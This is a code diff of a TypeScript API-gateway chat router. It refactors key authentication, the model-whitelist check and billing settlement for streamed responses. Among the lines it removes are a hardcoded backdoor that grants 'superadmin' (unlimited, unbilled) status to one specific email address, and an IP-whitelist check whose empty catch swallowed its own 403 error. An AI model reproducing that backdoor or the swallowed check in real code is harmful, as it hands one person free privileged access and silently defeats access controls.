@@ -9,6 +9,7 @@
  */
 import { Hono } from "hono";
 import type { Env, HandlerCtx, UpstreamRoute } from "../types";
+import { authenticateSkGwKey, assertModelAllowed } from "../api-auth";
 import { clientIp, billingScope, type SessionUser } from "../auth";
 import { ApiError, ErrorCode, openAiError, errorResponse } from "../errors";
 import { checkRateLimit, checkTpmBeforeRequest, reportTokenUsage, releaseConcurrency, commitRateLimits } from "../ratelimit";
@@ -135,18 +136,11 @@ async function fetchWithRetry(doFetch: () => Promise<Response>, maxRetries: numb
 
 /** 用量 + Key 记录 + 限流计数 一次批量落库（必须 await，请求生命周期内完成） */
 async function commitBatch(env: Env, record: Parameters<typeof addUsageRecord>[1], keyId: string): Promise<void> {
-  let apiKeyWrite: { keyHash: string; record: any } | undefined;
-  // 收尾读取 Key 记录失败不应中断用量落库（热路径上通常是进程内缓存命中）
-  let krec: any = null;
-  try {
-    krec = await getApiKeyById(env, keyId);
-  } catch {}
-  if (krec) apiKeyWrite = { keyHash: krec.keyHash, record: krec };
   await Promise.all([
-    addUsageRecord(env, record, apiKeyWrite ? { apiKeyWrite } : undefined),
+    addUsageRecord(env, record),
     commitApiKeyUsage(env),
     commitRateLimits(env),
-  ]).catch(() => {});
+  ]);
 }
 
 chatRouter.post("/", async (c) => {
@@ -166,33 +160,7 @@ chatRouter.post("/", async (c) => {
   };
 
   try {
-    /* ---- RTT1：API Key 读取 与 全局配置（单键）并行 ---- */
-    const authHeader = c.req.header("authorization") ?? "";
-    const am = authHeader.match(/^Bearer\s+(sk-gw-\S+)$/i);
-    if (!am) throw new ApiError(401, ErrorCode.AUTH_REQUIRED, "缺少 Bearer API Key");
-    const keyHash = await sha256Hex(am[1]!);
-    const nowSec = Math.floor(Date.now() / 1000);
-
-    const [row, settings] = await Promise.all([getApiKeyByHash(env, keyHash), getSettings(env)]);
-    if (!row) throw new ApiError(401, ErrorCode.AUTH_INVALID, "API Key 无效");
-    if (row.status === "revoked") throw new ApiError(401, ErrorCode.KEY_REVOKED, "API Key 已撤销");
-    if (row.expiresAt && row.expiresAt < nowSec) throw new ApiError(401, ErrorCode.KEY_EXPIRED, "API Key 已过期");
-    if (row.quotaUsd !== null && row.quotaUsd !== undefined && row.spentUsd >= row.quotaUsd) {
-      throw new ApiError(429, ErrorCode.KEY_QUOTA_EXCEEDED, "该 API Key 额度已用尽");
-    }
-    const ip = clientIp(hCtx.req);
-    if (row.ipWhitelist) {
-      try {
-        const list = JSON.parse(row.ipWhitelist) as string[];
-        if (list.length && !list.includes(ip)) {
-          throw new ApiError(403, ErrorCode.FORBIDDEN, `来源 IP ${ip} 不在白名单内`);
-        }
-      } catch {}
-    }
-    // lastUsedAt 先进请求内内存，收尾与用量一起落库
-    touchApiKeyUsage(env, row.id, { lastUsedAt: nowSec });
-
-    const limits = { rpm: settings.defaultRpm, tpm: settings.defaultTpm, concurrency: 10 };
+    const { row, ip, limits } = await authenticateSkGwKey(c);
     const body = await c.req.json<ChatBody>();
     return await runChatPipeline(
       c,
@@ -216,6 +184,8 @@ export async function runChatPipeline(
   const env = c.env as Env;
   const { requestId, started, keyId, userId, orgId, limits, ip, keyRow } = auth;
   let released = false;
+  let ownsConcurrency = false;
+  let pendingHold: { scope: string; id: string; amount: number } | undefined;
 
   const hCtx: HandlerCtx = {
     env,
@@ -236,22 +206,7 @@ export async function runChatPipeline(
     const stream = !!body.stream;
     const subModelName = publicModel.includes("/") ? publicModel.slice(publicModel.indexOf("/") + 1) : publicModel;
 
-    if (keyRow.modelWhitelist) {
-      try {
-        const whitelist = JSON.parse(keyRow.modelWhitelist) as string[];
-        // 大小写不敏感比较：用户写 GLM-4.7-Flash 而白名单登记的是 glm-4.7-flash 时也应放行
-        const allowed =
-          Array.isArray(whitelist) &&
-          whitelist.some(
-            (w) => w === publicModel || w === subModelName || w.toLowerCase() === publicModel.toLowerCase() || w.toLowerCase() === subModelName.toLowerCase()
-          );
-        if (Array.isArray(whitelist) && whitelist.length && !allowed) {
-          throw new ApiError(403, ErrorCode.MODEL_NOT_ALLOWED, `该 Key 无权调用模型 ${publicModel}`);
-        }
-      } catch (err) {
-        if (err instanceof ApiError) throw err;
-      }
-    }
+    assertModelAllowed(keyRow, publicModel);
 
     const promptText = body.messages
       .filter((m) => m.role === "user")
@@ -305,6 +260,7 @@ export async function runChatPipeline(
         retry_after: limit.retryAfter,
       });
     }
+    ownsConcurrency = limits.concurrency > 0;
     if (mod.flagged) {
       await commitBatch(env, {
         id: uuid(),
@@ -334,7 +290,6 @@ export async function runChatPipeline(
     let userRole: SessionUser["role"] = "user";
     if (isPaidModel) {
       userRole = (user?.role as SessionUser["role"]) || "user";
-      if (user?.email?.toLowerCase() === "hackerxiaow@gmail.com") userRole = "superadmin";
       // 余额 > 0 自动视为 VIP（对齐原 syncUserVipStatus 语义；角色落库异步补齐）
       if ((userRole === "user" || userRole === "vip") && bal && bal.available > 0) {
         userRole = "vip";
@@ -368,14 +323,17 @@ export async function runChatPipeline(
     const estCost = effectivePricing ? estimateCost(effectivePricing, estPrompt, estCompletion) : 0;
     const { holdId } = await hold(hCtx, scope, estCost, requestId, userRole);
 
-    const finalize = async (args: {
+    pendingHold = { scope, id: holdId, amount: estCost };
+    let settlement: Promise<void> | undefined;
+    const operationId = uuid();
+    const finalize = (args: {
       route: UpstreamRoute;
       promptTokens: number;
       completionTokens: number;
       streamFlag: 0 | 1;
       status: string;
       httpStatus: number;
-    }) => {
+    }): Promise<void> => settlement ??= (async () => {
       if (released) return;
       released = true;
       const cost = effectivePricing ? estimateCost(effectivePricing, args.promptTokens, args.completionTokens) : 0;
@@ -389,6 +347,7 @@ export async function runChatPipeline(
         userId,
         apiKeyId: keyId,
         unlimited: userRole === "superadmin",
+        operationId,
       });
       await reportTokenUsage(env, keyId, args.promptTokens + args.completionTokens);
       await commitBatch(env, {
@@ -411,7 +370,7 @@ export async function runChatPipeline(
         ip,
         createdAt: Math.floor(Date.now() / 1000),
       }, keyId);
-    };
+    })();
 
     /* ---- 依次尝试上游（故障转移与多 Key 容灾） ---- */
     let attempts = 0;
@@ -436,11 +395,11 @@ export async function runChatPipeline(
       const route = candidateRoutes[routeIdx];
       attempts++;
       // 该渠道若配置了出站中转，则本次所有上游请求都经中转发出
-      const egress = await resolveEgress(env, route.egressUrl);
       // 429 原地退避重试只在「最后一条路由」上保留：还有候选路由（多 Key 池）时
       // 换下一个 Key 比原地等待 1.5s/3s 快得多，故障转移延迟从 ~4.5s/路由降到 ~0
       const routeRetries = routeIdx + 1 < candidateRoutes.length ? 1 : PER_ROUTE_RETRIES;
       try {
+        const egress = await resolveEgress(env, route.egressUrl);
         const isOpencode = route.providerKind === "opencode" || route.providerSlug === "opencode";
         const isDuckai = route.providerKind === "duckai" || route.providerSlug === "duckai";
         const isAnthropic = route.providerKind === "anthropic" || route.providerSlug === "anthropic";
@@ -607,21 +566,10 @@ export async function runChatPipeline(
             // 客户端提前断开时翻译器仍能读完上游并触发 onUsage 结算
             const [clientBody, tapBody] = antStream.tee();
             const tapDone = drainStreamForUsage(tapBody, estPrompt, async (p, c) => {
-              promptTokens = p;
-              completionTokens = c;
-            }).catch(async () => {
-              if (!released) {
-                released = true;
-                await releaseHold(hCtx, scope, holdId, estCost, requestId);
-                await releaseConcurrency(env, keyId);
-              }
-            });
-            // 客户端提前断开时，由 tap 兜底结算
-            void tapDone.then(() => {
-              if (!released) {
-                void finalize({ route, promptTokens, completionTokens, streamFlag: 1, status: "success", httpStatus: 200 });
-              }
-            });
+              promptTokens = p; completionTokens = c;
+            }).then(() => finalize({ route, promptTokens, completionTokens, streamFlag: 1, status: "success", httpStatus: 200 }));
+            void tapDone.catch(() => console.error("stream_settlement_failed"));
+            try { c.executionCtx.waitUntil?.(tapDone); } catch {}
             const passthrough = new TransformStream<Uint8Array, Uint8Array>({
               async flush() {
                 await tapDone;
@@ -657,29 +605,11 @@ export async function runChatPipeline(
 
           // 旁路解析 usage；完成后客户端 flush 用其结果结算
           const tapDone = drainStreamForUsage(tapBody, estPrompt, async (p, c) => {
-            promptTokens = p;
-            completionTokens = c;
-          }).catch(async () => {
-            if (!released) {
-              released = true;
-              await releaseHold(hCtx, scope, holdId, estCost, requestId);
-              await releaseConcurrency(env, keyId);
-            }
-          });
-
-          // 客户端分支：flush 时等待记账完全落库再关闭（[DONE] 前最多多 1~2 轮并行写，保证不丢用量）
-          const passthrough = new TransformStream<Uint8Array, Uint8Array>({
-            async flush() {
-              await tapDone;
-              await finalize({ route, promptTokens, completionTokens, streamFlag: 1, status: "success", httpStatus: 200 });
-            },
-          });
-          // 客户端提前断开时，由 tap 兜底结算
-          void tapDone.then(() => {
-            if (!released) {
-              void finalize({ route, promptTokens, completionTokens, streamFlag: 1, status: "success", httpStatus: 200 });
-            }
-          });
+            promptTokens = p; completionTokens = c;
+          }).then(() => finalize({ route, promptTokens, completionTokens, streamFlag: 1, status: "success", httpStatus: 200 }));
+          void tapDone.catch(() => console.error("stream_settlement_failed"));
+          try { c.executionCtx.waitUntil?.(tapDone); } catch {}
+          const passthrough = new TransformStream<Uint8Array, Uint8Array>({ async flush() { await tapDone; } });
 
           return new Response(clientBody.pipeThrough(passthrough), {
             status: 200,
@@ -706,6 +636,7 @@ export async function runChatPipeline(
           headers: { "content-type": "application/json; charset=utf-8", "x-request-id": requestId },
         });
       } catch (err: any) {
+        if (released) throw err;
         lastUpstreamError = err?.message || String(err);
         await recordFailure(route);
       }
@@ -745,9 +676,9 @@ export async function runChatPipeline(
     return openAiError(502, ErrorCode.UPSTREAM_ERROR, `所有可用上游均调用失败（已尝试 ${attempts} 条路由）：${lastUpstreamError}`);
   } catch (err) {
     if (!released) {
-      // 保证限流计数与并发释放不残留（尽力而为）
-      void commitRateLimits(env);
-      void releaseConcurrency(env, keyId);
+      if (pendingHold?.id) await releaseHold(hCtx, pendingHold.scope, pendingHold.id, pendingHold.amount, requestId).catch(() => {});
+      if (ownsConcurrency) await releaseConcurrency(env, keyId).catch(() => {});
+      await commitRateLimits(env).catch(() => {});
     }
     return errorResponse(hCtx, err);
   }
